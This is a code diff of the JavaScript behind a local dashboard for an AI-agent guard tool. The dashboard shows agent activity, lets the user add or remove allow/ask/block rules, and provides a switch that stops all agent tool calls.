   var $ = function (id) { return document.getElementById(id); };
+  var one = function (sel) { return document.querySelector(sel); };
+  var each = function (sel, f) { Array.prototype.forEach.call(document.querySelectorAll(sel), f); };
   function api(method, path, body) {
     return fetch(path, { method: method, headers: { 'x-costorah-token': token || '', 'content-type': 'application/json' }, body: body ? JSON.stringify(body) : undefined })
       .then(function (r) { return r.json().then(function (j) { if (!r.ok) throw new Error(j.error || r.status); return j; }); });
@@ -87,87 +393,205 @@
   function el(tag, text, cls) { var e = document.createElement(tag); if (text != null) e.textContent = text; if (cls) e.className = cls; return e; }
   function ago(ts) { var s = Math.max(0, Date.now() / 1000 - ts); return s < 60 ? Math.floor(s) + 's ago' : s < 3600 ? Math.floor(s / 60) + 'm ago' : s < 86400 ? Math.floor(s / 3600) + 'h ago' : Math.floor(s / 86400) + 'd ago'; }
   function esc(s) { return s.replace(/[.*+?^${}()|[\]\\]/g, '\\$&'); }
+  function setText(sel, text) { each(sel, function (x) { x.textContent = text; }); }
+  var toastTimer;
+  function toast(text, bad) { var t = $('toast'); t.textContent = text; t.className = 'toast' + (bad ? ' err' : ''); clearTimeout(toastTimer); toastTimer = setTimeout(function () { t.textContent = ''; }, 4000); }
+
+  // ---- theme: the device's choice unless one is picked here (remembered in this browser)
+  function setTheme(t) { if (t) document.documentElement.setAttribute('data-theme', t); else document.documentElement.removeAttribute('data-theme'); }
+  try { setTheme(localStorage.getItem('costorah-theme')); } catch (e) {}
+  each('[data-theme-toggle]', function (b) {
+    b.onclick = function () {
+      var t = document.documentElement.getAttribute('data-theme');
+      var dark = t === 'dark' || (!t && window.matchMedia && matchMedia('(prefers-color-scheme: dark)').matches);
+      t = dark ? 'light' : 'dark'; setTheme(t); try { localStorage.setItem('costorah-theme', t); } catch (e) {}
+    };
+  });
+
+  // ---- pages
+  function show() {
+    var v = (location.hash.match(/^#\/(\w+)/) || [])[1] || 'overview';
+    if (!one('[data-view="' + v + '"]')) v = 'overview';
+    each('[data-view]', function (s) { s.hidden = s.getAttribute('data-view') !== v; });
+    each('[data-nav]', function (a) { if (a.getAttribute('data-nav') === v) a.setAttribute('aria-current', 'page'); else a.removeAttribute('aria-current'); });
+  }
+  window.addEventListener('hashchange', show);
+  show();
+
+  // ---- the welcome panel stays until hidden (remembered in this browser)
+  var introHidden = false;
+  try { introHidden = localStorage.getItem('costorah-intro') === 'hidden'; } catch (e) {}
+  $('intro').hidden = introHidden;
+  $('intro-hide').onclick = function () { $('intro').hidden = true; try { localStorage.setItem('costorah-intro', 'hidden'); } catch (e) {} };
+  function step(name, done) { one('#intro [data-step="' + name + '"]').className = done ? 'done' : ''; }
+
+  // ---- one step of activity, with the buttons the server says make sense (r.kind, r.rule_actions)
   var labels = { allow: 'Always allow', ask: 'Always ask', deny: 'Always block' };
+  var words = { allow: 'Allowed', ask: 'Asked you', deny: 'Blocked' };
+  var chipFor = { allow: 'chip chip-lime', ask: 'chip chip-orange', deny: 'chip chip-red' };
+  function isStep(r) { return r.what === 'action' || r.what === 'stepup'; }
+  // the record's own words, except rule changes, which are stored as JSON
+  function describe(r) {
+    var d = r.detail.replace(/^[0-9a-f]{64} /, '');
+    if (r.what === 'rule.add' || r.what === 'rule.remove') {
+      try {
+        var j = JSON.parse(d);
+        return (r.what === 'rule.add' ? 'Rule added: ' : 'Rule removed: ') + (ruleWords[j.action] || j.action) + ' ' + j.tool + ' ' + (j.match || '(every call)') + (j.reason ? ' (' + j.reason + ')' : '');
+      } catch (e) { return d; }
+    }
+    return d;
+  }
+  function row(r) {
+    var li = el('li'), txt = el('span', null, 'txt');
+    txt.appendChild(el('span', describe(r), 'what'));
+    txt.appendChild(el('span', ago(r.ts) + ' · ' + (r.session === 'person' ? 'you' : r.session), 'when'));
+    li.appendChild(txt);
+    var pc = el('span', null, 'pillcell');
+    var chip = el('span', isStep(r) ? words[r.kind] : r.what + ' ' + r.decision, isStep(r) ? chipFor[r.kind] : 'chip');
+    chip.title = r.decision;
+    pc.appendChild(chip); li.appendChild(pc);
+    var btns = el('div', null, 'btns');
+    if (r.what === 'stepup' && r.decision === 'required') {
+      var fb = el('button', 'Not needed', 'chip'); fb.type = 'button';
+      fb.title = 'Mark this question as a false alarm (kept on this laptop only)';
+      fb.onclick = function () { api('POST', '/v1/false-alarm', { seq: r.seq }).then(function () { fb.textContent = 'Marked'; fb.disabled = true; }).catch(function (e) { toast(e.message, true); }); };
+      btns.appendChild(fb);
+    }
+    // a local "allow" cannot lift a block, so blocked rows get no "Always allow" (the server decides); a step that was
+    // already let through needs no "Always allow"
+    (r.rule_actions || []).filter(function (a) { return !(a === 'allow' && r.kind === 'allow'); }).forEach(function (a) {
+      var b = el('button', labels[a], 'chip'); b.type = 'button';
+      b.onclick = function () {
+        if (!confirm(labels[a] + ' "' + r.tool + ' ' + r.target + '"?')) return;
+        api('POST', '/v1/rules', { tool: r.tool, match: '^' + esc(r.target), action: a, reason: 'set from the dashboard' })
+          .then(function () { toast('Rule added: ' + labels[a].toLowerCase() + ' ' + r.target); refresh(); }).catch(function (e) { toast(e.message, true); });
+      };
+      btns.appendChild(b);
+    });
+    if (btns.childNodes.length) li.appendChild(btns);
+    return li;
+  }
+  function fill(list, rows, empty) {
+    list.textContent = '';
+    rows.forEach(function (r) { list.appendChild(row(r)); });
+    if (!rows.length) list.appendChild(el('li', empty, 'empty'));
+  }
+
+  var filter = 'all';
+  each('[data-filter]', function (b) {
+    b.onclick = function () { filter = b.getAttribute('data-filter'); each('[data-filter]', function (x) { x.setAttribute('aria-pressed', String(x === b)); }); refresh(); };
+  });
+
+  // ---- rules page: add and remove
+  var ruleWords = { allow: 'Allow', ask: 'Ask', deny: 'Block' };
+  $('rule-form').onsubmit = function (ev) {
+    ev.preventDefault();
+    var how = $('rf-how').value, text = $('rf-text').value.trim();
+    var rule = { tool: $('rf-tool').value, action: $('rf-action').value };
+    if (how !== 'any') {
+      if (!text) { toast('Type the text to look for, or pick "is anything".', true); return; }
+      rule.match = how === 'starts' ? '^' + esc(text) : how === 'contains' ? esc(text) : text;
+    }
+    if ($('rf-reason').value.trim()) rule.reason = $('rf-reason').value.trim();
+    api('POST', '/v1/rules', rule).then(function () { $('rf-text').value = ''; $('rf-reason').value = ''; toast('Rule added.'); refresh(); }).catch(function (e) { toast(e.message, true); });
+  };
+
+  // ---- everything on the page, every 3 seconds
   var killed = false;
   function refresh() {
-    if (!token) { $('err').textContent = 'Open this page with `aineb-agent dashboard` so it gets your local key.'; return; }
+    if (!token) { $('err').hidden = false; $('err').textContent = 'Open this page with `aineb-agent dashboard`, so it gets this laptop\'s local key.'; return; }
     api('GET', '/v1/status').then(function (s) {
       killed = s.kill_switch;
-      $('c-kill').textContent = killed ? 'ON: all tool calls refused' : 'off';
-      $('kill').textContent = killed ? 'Let agents run again' : 'Stop all agents';
-      $('kill').className = 'kill' + (killed ? ' on' : '');
-      $('c-audit').textContent = s.audit_records;
-      $('c-sess').textContent = s.sessions_with_state;
-      $('err').textContent = s.rules_error ? 'Your rules file has an error: ' + s.rules_error : '';
       var g = s.guard || {}, on = [];
       if (g.claude_code_hooks) on.push('Claude Code');
       if (g.cursor_hooks) on.push('Cursor');
       if ((g.mcp_files || []).length) on.push('MCP servers');
-      $('intro-title').textContent = on.length ? 'Protection is on' : 'Costorah is running, but no agent is connected yet';
-      $('intro-agents').textContent = on.length ? '· guarding ' + on.join(', ') : '· run aineb-agent setup in a terminal';
-      if (s.state_dir) $('intro-rules').textContent = s.state_dir.replace(/\/+$/, '') + '/rules.json';
-    }).catch(function (e) { $('err').textContent = 'Costorah is not reachable: ' + e.message; });
-    api('GET', '/v1/limits').then(function (l) { $('c-spend').textContent = l.spent_today_usd.toFixed(2); }).catch(function () {});
+      $('err').hidden = !s.rules_error;
+      $('err').textContent = s.rules_error ? 'Your rules file has an error, so the last good rules still apply: ' + s.rules_error : '';
+      $('protect').className = 'panel-glow card' + (killed ? ' stopped' : '');
+      each('[data-switch]', function (x) { x.className = 'switch' + (killed ? ' off' : ''); });
+      setText('[data-switch-word]', killed ? 'Stopped' : 'On');
+      setText('[data-guarding]', killed ? 'Every agent step is refused until you let them run again' : on.length ? 'Guarding ' + on.join(', ') : 'No agent connected yet: run aineb-agent setup');
+      $('kill').lastChild.textContent = killed ? 'Let agents run again' : 'Stop all agents now';
+      $('kill').firstChild.firstChild.setAttribute('href', killed ? '#i-play' : '#i-stop');
+      setText('[data-prot-word]', killed ? 'Stopped' : 'On');
+      setText('[data-prot-big]', killed ? 'All agents stopped' : on.length ? 'Guarding ' + on.length + (on.length === 1 ? ' thing' : ' things') : 'Nothing connected');
+      setText('[data-prot-sub]', on.join(' · ') || 'run aineb-agent setup');
+      setText('[data-audit]', s.audit_records);
+      setText('[data-version]', 'aineb-agent ' + s.version);
+      setText('[data-rules-path]', 'Saved in ' + (s.state_dir || '').replace(/\/+$/, '') + '/rules.json, which agents cannot change.');
+      var web = s.cloud ? s.cloud.web_rules || 0 : 0;
+      setText('[data-web-rules], [data-web-rules-2]', s.cloud ? (web ? 'Plus ' + web + ' rule(s) from your Costorah account, which can only make things stricter.' : 'Rules you set on the web page apply here too.') : 'Connect your account (aineb-agent login) to also use rules set on the web for all your computers.');
+      step('agent', on.length > 0);
+      var port = String(s.listen || '127.0.0.1:7460').split(':').pop();
+      setText('[data-tunnel]', 'ssh -N -L ' + port + ':127.0.0.1:' + port + ' you@this-server');
+      var facts = [
+        ['Agents guarded', on.length ? on.join(', ') : 'none yet (aineb-agent setup)'],
+        ['MCP config files', (g.mcp_files || []).length ? g.mcp_files.join(', ') : 'none run through Costorah'],
+        ['Allowed hosts', s.egress_mode + ' mode (aineb-agent egress)'],
+        ['Decoy credentials', s.canaries ? s.canaries + ' planted' : 'none (aineb-agent canary plant)'],
+        ['Account', s.cloud ? s.cloud.email + ' on ' + s.cloud.server : 'not connected (aineb-agent login)'],
+        ['Service', s.listen + ', version ' + s.version],
+        ['State folder', s.state_dir],
+      ];
+      var dl = one('[data-facts]'); dl.textContent = '';
+      facts.forEach(function (f) { dl.appendChild(el('dt', f[0])); dl.appendChild(el('dd', String(f[1]))); });
+    }).catch(function (e) { $('err').hidden = false; $('err').textContent = 'Costorah is not reachable: ' + e.message + '. Is the service running? Try aineb-agent doctor.'; });
+    api('GET', '/v1/limits').then(function (l) { setText('[data-spend]', l.spent_today_usd.toFixed(2)); }).catch(function () {});
     api('GET', '/v1/stats?days=7').then(function (st) {
-      $('c-asks').textContent = st.calls ? st.asks_per_200.toFixed(2) + (st.false_alarms ? ' (' + st.false_alarms + ' not needed)' : '') : '–';
+      setText('[data-calls]', st.calls);
+      setText('[data-asked-7]', st.asked);
+      var c = one('[data-q-chips]'); c.textContent = '';
+      c.appendChild(el('span', st.asked + ' asked', 'chip chip-orange'));
+      c.appendChild(el('span', st.blocked + ' blocked', 'chip chip-red'));
+      if (st.answered_on_phone) c.appendChild(el('span', st.answered_on_phone + ' on your phone', 'chip chip-lime'));
+      if (st.false_alarms) c.appendChild(el('span', st.false_alarms + ' not needed', 'chip'));
+      setText('[data-per200]', st.calls ? st.asks_per_200.toFixed(2) + ' questions per 200 steps.' : 'No agent steps yet this week.');
     }).catch(function () {});
     api('GET', '/v1/audit?n=100').then(function (rows) {
-      var tb = $('log'); tb.textContent = '';
-      // the welcome stays until it is hidden (remembered in this browser); its "nothing yet" line goes once an agent acted
-      $('intro-empty').hidden = rows.some(function (r) { return r.what === 'action' || r.what === 'stepup'; });
-      rows.reverse().forEach(function (r) {
-        var tr = el('tr');
-        tr.appendChild(el('td', ago(r.ts), 'muted'));
-        tr.appendChild(el('td', r.session, 'muted'));
-        var td = el('td'); td.appendChild(el('span', r.what + ' ' + r.decision, 'pill ' + r.kind)); tr.appendChild(td);
-        tr.appendChild(el('td', r.detail.replace(/^[0-9a-f]{64} /, ''), 'detail'));
-        var act = el('td');
-        if (r.what === 'stepup' && r.decision === 'required') {
-          var fb = el('button', 'Not needed');
-          fb.title = 'Mark this question as a false alarm (kept on this laptop only)';
-          fb.onclick = function () {
-            api('POST', '/v1/false-alarm', { seq: r.seq }).then(function (x) { fb.textContent = 'Marked'; fb.disabled = true; }).catch(function (e) { alert(e.message); });
-          };
-          act.appendChild(fb);
-        }
-        // the server says which buttons make sense: a local "allow" cannot lift a block, so blocked rows get none
-        (r.rule_actions || []).forEach(function (a) {
-          var b = el('button', labels[a]);
-          b.onclick = function () {
-            if (!confirm(labels[a] + ' "' + r.tool + ' ' + r.target + '"?')) return;
-            api('POST', '/v1/rules', { tool: r.tool, match: '^' + esc(r.target), action: a, reason: 'set from the dashboard' }).then(refresh).catch(function (e) { alert(e.message); });
-          };
-          act.appendChild(b);
-        });
-        tr.appendChild(act);
-        tb.appendChild(tr);
-      });
+      rows.reverse();
+      var steps = rows.filter(isStep);
+      step('seen', steps.length > 0);
+      fill(one('[data-recent]'), rows.slice(0, 6), 'Nothing yet.');
+      fill(one('[data-all]'), rows.filter(function (r) { return filter === 'all' || (isStep(r) && r.kind === filter); }),
+        filter === 'all' ? 'Nothing yet. Steps appear here as soon as an agent asks for one.' : 'No steps like this in the last 100.');
+      var asked = steps.filter(function (r) { return r.what === 'stepup' && r.decision === 'required' && Date.now() / 1000 - r.ts < 86400; }).length;
+      each('[data-asked]', function (x) { x.hidden = !asked; x.textContent = asked; x.title = asked + ' question(s) in the last 24 hours'; });
     }).catch(function () {});
     api('GET', '/v1/rules').then(function (f) {
-      var tb = $('rules'); tb.textContent = '';
-      (f.rules || []).forEach(function (r) {
-        var tr = el('tr');
-        tr.appendChild(el('td', r.tool, 'detail')); tr.appendChild(el('td', r.match || '(any)', 'detail'));
-        var td = el('td'); td.appendChild(el('span', r.action, 'pill ' + r.action)); tr.appendChild(td);
-        tr.appendChild(el('td', r.reason || '', 'muted'));
-        tb.appendChild(tr);
+      var rules = f.rules || [];
+      setText('[data-rule-count]', rules.length);
+      var counts = { deny: 0, ask: 0, allow: 0 };
+      rules.forEach(function (r) { counts[r.action] = (counts[r.action] || 0) + 1; });
+      var c = one('[data-rule-chips]'); c.textContent = '';
+      if (counts.deny) c.appendChild(el('span', counts.deny + ' block', 'chip chip-red'));
+      if (counts.ask) c.appendChild(el('span', counts.ask + ' ask first', 'chip chip-orange'));
+      if (counts.allow) c.appendChild(el('span', counts.allow + ' allow', 'chip chip-lime'));
+      if (!rules.length) c.appendChild(el('span', 'built-in protection only', 'chip'));
+      step('rules', rules.length > 0);
+      var list = one('[data-rules]'); list.textContent = '';
+      rules.forEach(function (r, i) {
+        var li = el('li');
+        var pc = el('span', null, 'pillcell'); pc.appendChild(el('span', ruleWords[r.action] || r.action, chipFor[r.action] || 'chip')); li.appendChild(pc);
+        var txt = el('span', null, 'txt'); var line = el('span'); line.appendChild(el('span', r.tool + ' ', 'rule-tool')); line.appendChild(el('code', r.match || '(every call)')); txt.appendChild(line);
+        if (r.reason) txt.appendChild(el('span', r.reason, 'when'));
+        li.appendChild(txt);
+        var rm = el('button', 'Remove', 'chip'); rm.type = 'button';
+        rm.onclick = function () {
+          if (!confirm('Remove the rule "' + (ruleWords[r.action] || r.action) + ' ' + r.tool + ' ' + (r.match || '') + '"?')) return;
+          // the server checks that rule n is still this one, so a file changed meanwhile is not cut wrongly
+          api('POST', '/v1/rules/remove', { n: i + 1, tool: r.tool, match: r.match || null }).then(function () { toast('Rule removed.'); refresh(); }).catch(function (e) { toast(e.message, true); });
+        };
+        li.appendChild(rm);
+        list.appendChild(li);
       });
-      if (!(f.rules || []).length) { var tr = el('tr'); var td = el('td', 'No rules of your own yet. Use the buttons next to an activity row.', 'muted'); td.colSpan = 4; tr.appendChild(td); tb.appendChild(tr); }
+      if (!rules.length) list.appendChild(el('li', 'No rules of your own yet. Costorah\'s built-in protection applies.', 'empty'));
     }).catch(function () {});
   }
-  function showIntro(show) {
-    $('intro').hidden = !show; $('help').hidden = show;
-    try { if (show) localStorage.removeItem('costorah-intro'); else localStorage.setItem('costorah-intro', 'hidden'); } catch (e) {}
-  }
-  var hidden = false;
-  try { hidden = localStorage.getItem('costorah-intro') === 'hidden'; } catch (e) {}
-  $('intro').hidden = hidden; $('help').hidden = !hidden;
-  $('intro-hide').onclick = function () { showIntro(false); };
-  $('help').onclick = function () { showIntro(true); };
   $('kill').onclick = function () {
     var on = !killed;
     if (on && !confirm('Stop every agent tool call now?')) return;
-    api('POST', '/v1/kill', { on: on }).then(refresh).catch(function (e) { alert(e.message); });
+    api('POST', '/v1/kill', { on: on }).then(function () { toast(on ? 'All agents stopped.' : 'Agents can run again.'); refresh(); }).catch(function (e) { toast(e.message, true); });
   };
   refresh();
   setInterval(refresh, 3000);
